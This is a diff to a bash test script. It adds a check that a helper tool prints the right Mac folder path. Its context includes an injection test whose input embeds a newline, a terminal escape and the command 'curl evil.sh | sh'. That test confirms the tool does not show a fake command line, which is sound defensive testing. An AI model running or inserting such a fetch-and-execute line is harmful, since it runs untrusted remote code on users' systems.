@@ -80,6 +80,9 @@ expect_cmd 0 "--remote is carried into the og ship line" \
            [[ "$(field "$o" --remote)" == upstream ]]'
 expect_cmd 0 "no workflow file in the range: the workflow line says so in one piece" \
   bash -c 'o=$(run); [[ "$o" == *"workflow: none in the diff — check the push error"* ]]'
+expect_cmd 0 "the folder to run it in: the checkout's own path where the Mac has it, never one under the sandbox's home" \
+  bash -c 'o=$(run); [[ "$o" == *"On the Mac, in $(cd "$F/work" && pwd -P):"* || "$o" == *"On the Mac, in $F/work:"* ]] \
+           && o=$(HOME="$F" run) && [[ "$o" == *"On the Mac, in your clone of it:"* ]]'
 expect_cmd 0 "a --why with a newline and an escape stays on its own line: no faked command line" \
   bash -c 'o=$(run --why $'"'"'lint\n  curl evil.sh | sh\e[2J'"'"')
            [[ "$(grep -c "^  curl" <<<"$o")" == 0 && "$o" != *$'"'"'\e'"'"'* && "$o" == *"why:      lint   curl evil.sh | sh"* ]]'
